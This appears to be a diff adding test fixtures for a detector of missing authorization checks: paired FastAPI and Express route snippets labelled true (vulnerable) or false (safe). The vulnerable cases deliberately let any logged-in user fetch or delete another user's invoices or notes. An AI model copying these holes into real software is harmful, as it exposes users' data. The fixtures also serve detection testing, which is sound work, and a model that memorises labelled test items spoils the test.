+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py beanie delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.find_one(Invoice.id == invoice_id, Invoice.user_id == user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py mongo delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.invoices.find_one({'_id': ObjectId(invoice_id)})\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py mongo delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.invoices.find_one({'_id': ObjectId(invoice_id), 'user_id': user.id})\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py raw sql delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.fetchrow('SELECT * FROM invoices WHERE id = $1', invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py raw sql delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.fetchrow('SELECT * FROM invoices WHERE id = $1 AND user_id = $2', invoice_id, user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py raw sql %s delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    cur.execute('SELECT * FROM invoices WHERE id = %s', (invoice_id,)); inv = cur.fetchone()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py raw sql %s delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    cur.execute('SELECT * FROM invoices WHERE id = %s AND owner_id = %s', (invoice_id, user.id)); inv = cur.fetchone()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py annotated delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py annotated delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).get(invoice_id)\n    if inv.user_id != user.id: raise HTTPException(403)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py delete sql delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    await db.execute('DELETE FROM invoices WHERE id = $1', invoice_id); inv = None\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py delete sql delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    await db.execute('DELETE FROM invoices WHERE id = $1 AND user_id = $2', invoice_id, user.id); inv = None\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "js findUnique delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await prisma.invoice.findUnique({ where: { id: req.params.id } });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js findUnique delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await prisma.invoice.findFirst({ where: { id: req.params.id, userId: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js findById delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findById(req.params.id);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js findById delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findById(req.params.id);\n  if (String(inv.userId) !== req.user.id) return res.sendStatus(404);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js raw pg delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { rows: [inv] } = await pool.query('SELECT * FROM invoices WHERE id = $1', [req.params.id]);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js raw pg delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { rows: [inv] } = await pool.query('SELECT * FROM invoices WHERE id = $1 AND user_id = $2', [req.params.id, req.user.id]);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js raw mysql delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [[inv]] = await db.execute('SELECT * FROM invoices WHERE id = ?', [req.params.id]);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js raw mysql delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [[inv]] = await db.execute('SELECT * FROM invoices WHERE id = ? AND owner_id = ?', [req.params.id, req.user.id]);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js tagged sql delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await sql`SELECT * FROM invoices WHERE id = ${req.params.id}`;\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js tagged sql delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await sql`SELECT * FROM invoices WHERE id = ${req.params.id} AND user_id = ${req.user.id}`;\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js knex delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where({ id: req.params.id }).first();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js knex delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where({ id: req.params.id, user_id: req.user.id }).first();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js knex 2 delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where('id', req.params.id).first();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js knex 2 delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where('id', req.params.id).andWhere('user_id', req.user.id).first();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js drizzle delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await db.select().from(invoices).where(eq(invoices.id, req.params.id));\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js drizzle delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await db.select().from(invoices).where(and(eq(invoices.id, req.params.id), eq(invoices.userId, req.user.id)));\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js supabase admin delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { data: inv } = await supabaseAdmin.from('invoices').select('*').eq('id', req.params.id).single();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js supabase admin delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { data: inv } = await supabaseAdmin.from('invoices').select('*').eq('id', req.params.id).eq('user_id', req.user.id).single();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js typeorm delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await repo.findOneBy({ id: req.params.id });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js typeorm delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await repo.findOneBy({ id: req.params.id, user: { id: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js sequelize delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findByPk(req.params.id);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js sequelize delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findOne({ where: { id: req.params.id, userId: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js firestore delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = (await db.collection('invoices').doc(req.params.id).get()).data();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js firestore delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = (await db.collection('invoices').doc(req.params.id).get()).data();\n  if (inv.ownerId !== req.user.id) return res.sendStatus(404);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js mongo delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await db.collection('invoices').findOne({ _id: new ObjectId(req.params.id) });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js mongo delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await db.collection('invoices').findOne({ _id: new ObjectId(req.params.id), userId: req.user.id });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js destructured delete",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { id } = req.params;\n  const inv = await Invoice.findOne({ _id: id });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js destructured delete, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.delete('/invoices/:id', requireAuth, async (req, res) => {\n  const { id } = req.params;\n  const inv = await Invoice.findOne({ _id: id, owner: req.user._id });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js helper sql",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "import { getInvoice, removeInvoice } from './db.js';\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await getInvoice(req.params.id);\n  \n  res.json(inv);\n});\n",
+    "db.js": "export async function getInvoice(id) {\n  const { rows } = await pool.query('SELECT * FROM invoices WHERE id = $1', [id]);\n  return rows[0];\n}\n"
+   },
+   true
+  ],
+  [
+   "js helper sql, checked in the route",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "import { getInvoice, removeInvoice } from './db.js';\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await getInvoice(req.params.id);\n  if (inv.user_id !== req.user.id) return res.sendStatus(404);\n  res.json(inv);\n});\n",
+    "db.js": "export async function getInvoice(id) {\n  const { rows } = await pool.query('SELECT * FROM invoices WHERE id = $1', [id]);\n  return rows[0];\n}\n"
+   },
+   false
+  ],
+  [
+   "js helper with owner",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "import { getInvoice, removeInvoice } from './db.js';\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await getInvoice(req.params.id, req.user.id);\n  \n  res.json(inv);\n});\n",
+    "db.js": "export async function getInvoice(id, userId) {\n  const { rows } = await pool.query('SELECT * FROM invoices WHERE id = $1 AND user_id = $2', [id, userId]);\n  return rows[0];\n}\n"
+   },
+   false
+  ],
+  [
+   "js helper prisma",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "import { getInvoice, removeInvoice } from './db.js';\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await getInvoice(req.params.id);\n  \n  res.json(inv);\n});\n",
+    "db.ts": "export const getInvoice = (id: string) => prisma.invoice.findUnique({ where: { id } });\n"
+   },
+   true
+  ],
+  [
+   "js helper, own id",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "app.get('/me/invoice', requireAuth, async (req, res) => {\n  res.json(await getInvoice(req.user.invoiceId));\n});\n",
+    "db.js": "export async function getInvoice(id) {\n  const { rows } = await pool.query('SELECT * FROM invoices WHERE id = $1', [id]);\n  return rows[0];\n}\n"
+   },
+   false
+  ],
+  [
+   "py crud",
+   {
+    "requirements.txt": "fastapi\nsqlalchemy\n",
+    "main.py": "from fastapi import FastAPI, Depends\nimport crud\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\ndef one(invoice_id: int, db=Depends(get_db), user=Depends(current_user)):\n    inv = crud.get_invoice(db, invoice_id)\n    \n    return inv\n",
+    "crud.py": "def get_invoice(db, invoice_id: int):\n    return db.query(Invoice).filter(Invoice.id == invoice_id).first()\n"
+   },
+   true
+  ],
+  [
+   "py crud keyword",
+   {
+    "requirements.txt": "fastapi\nsqlalchemy\n",
+    "main.py": "from fastapi import FastAPI, Depends\nimport crud\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\ndef one(invoice_id: int, db=Depends(get_db), user=Depends(current_user)):\n    inv = crud.get_invoice(db=db, invoice_id=invoice_id)\n    \n    return inv\n",
+    "crud.py": "def get_invoice(db, invoice_id: int):\n    return db.query(Invoice).filter(Invoice.id == invoice_id).first()\n"
+   },
+   true
+  ],
+  [
+   "py crud checked",
+   {
+    "requirements.txt": "fastapi\nsqlalchemy\n",
+    "main.py": "from fastapi import FastAPI, Depends\nimport crud\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\ndef one(invoice_id: int, db=Depends(get_db), user=Depends(current_user)):\n    inv = crud.get_invoice(db, invoice_id)\n    if inv.user_id != user.id: raise HTTPException(404)\n    return inv\n",
+    "crud.py": "def get_invoice(db, invoice_id: int):\n    return db.query(Invoice).filter(Invoice.id == invoice_id).first()\n"
+   },
+   false
+  ],
+  [
+   "py crud owner",
+   {
+    "requirements.txt": "fastapi\nsqlalchemy\n",
+    "main.py": "from fastapi import FastAPI, Depends\nimport crud\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\ndef one(invoice_id: int, db=Depends(get_db), user=Depends(current_user)):\n    inv = crud.get_invoice(db, invoice_id, user.id)\n    \n    return inv\n",
+    "crud.py": "def get_invoice(db, invoice_id: int, user_id: int):\n    return db.query(Invoice).filter(Invoice.id == invoice_id, Invoice.user_id == user_id).first()\n"
+   },
+   false
+  ],
+  [
+   "supabase service key",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"next\":\"15.0.0\",\"@supabase/supabase-js\":\"2.45.0\"}}",
+    "lib/db.ts": "import { createClient } from '@supabase/supabase-js';\nexport const supabase = createClient(process.env.SUPABASE_URL!, process.env.SUPABASE_SERVICE_ROLE_KEY!);\n",
+    "app/api/invoices/[id]/route.ts": "import { supabase } from '@/lib/db';\nexport async function GET(req: Request, { params }: { params: { id: string } }) {\n  const { data } = await supabase.from('invoices').select('*').eq('id', params.id).single();\n  return Response.json(data);\n}\n"
+   },
+   true
+  ],
+  [
+   "supabase anon key",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"next\":\"15.0.0\",\"@supabase/supabase-js\":\"2.45.0\"}}",
+    "lib/db.ts": "import { createClient } from '@supabase/supabase-js';\nexport const supabase = createClient(process.env.SUPABASE_URL!, process.env.NEXT_PUBLIC_SUPABASE_ANON_KEY!);\n",
+    "app/api/invoices/[id]/route.ts": "import { supabase } from '@/lib/db';\nexport async function GET(req: Request, { params }: { params: { id: string } }) {\n  const { data } = await supabase.from('invoices').select('*').eq('id', params.id).single();\n  return Response.json(data);\n}\n"
+   },
+   false
+  ],
+  [
+   "supabase service key, owner",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"next\":\"15.0.0\",\"@supabase/supabase-js\":\"2.45.0\"}}",
+    "lib/db.ts": "import { createClient } from '@supabase/supabase-js';\nexport const supabase = createClient(process.env.SUPABASE_URL!, process.env.SUPABASE_SERVICE_ROLE_KEY!);\n",
+    "app/api/invoices/[id]/route.ts": "import { supabase } from '@/lib/db';\nexport async function GET(req: Request, { params }: { params: { id: string } }) {\n  const { data } = await supabase.from('invoices').select('*').eq('id', params.id).eq('user_id', user.id).single();\n  return Response.json(data);\n}\n"
+   },
+   false
+  ],
+  [
+   "py supabase service",
+   {
+    "requirements.txt": "fastapi\nsqlalchemy\n",
+    "db.py": "supabase = create_client(os.environ['SUPABASE_URL'], os.environ['SUPABASE_SERVICE_ROLE_KEY'])\n",
+    "main.py": "from fastapi import FastAPI, Depends\nfrom db import supabase\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\ndef one(invoice_id: str, user=Depends(current_user)):\n    return supabase.table('invoices').select('*').eq('id', invoice_id).single().execute().data\n"
+   },
+   true
+  ],
+  [
+   "public posts",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "app.get('/posts/:id', async (req, res) => {\n  const { rows } = await pool.query('SELECT * FROM posts WHERE id = $1', [req.params.id]);\n  res.json(rows[0]);\n});\n"
+   },
+   false
+  ],
+  [
+   "share token",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "app.get('/shared/:token', async (req, res) => {\n  const { rows } = await pool.query('SELECT * FROM documents WHERE share_token = $1', [req.params.token]);\n  res.json(rows[0]);\n});\n"
+   },
+   false
+  ],
+  [
+   "server action delete",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"next\":\"15.0.0\",\"@supabase/supabase-js\":\"2.45.0\"}}",
+    "app/actions.ts": "'use server';\nexport async function deleteNote(id: string) {\n  const session = await auth();\n  if (!session) throw new Error('no');\n  await db.delete(notes).where(eq(notes.id, id));\n}\n"
+   },
+   true
+  ],
+  [
+   "server action delete, owner",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"next\":\"15.0.0\",\"@supabase/supabase-js\":\"2.45.0\"}}",
+    "app/actions.ts": "'use server';\nexport async function deleteNote(id: string) {\n  const session = await auth();\n  if (!session) throw new Error('no');\n  await db.delete(notes).where(and(eq(notes.id, id), eq(notes.userId, session.user.id)));\n}\n"
+   },
+   false
+  ],
+  [
+   "admin route",
+   {
+    "package.json": "{\"name\":\"a\",\"dependencies\":{\"express\":\"4.21.0\"}}",
+    "server.js": "app.delete('/admin/invoices/:id', requireAuth, requireAdmin, async (req, res) => {\n  await pool.query('DELETE FROM invoices WHERE id = $1', [req.params.id]);\n  res.end();\n});\n"
+   },
+   false
+  ]
+ ]
+}
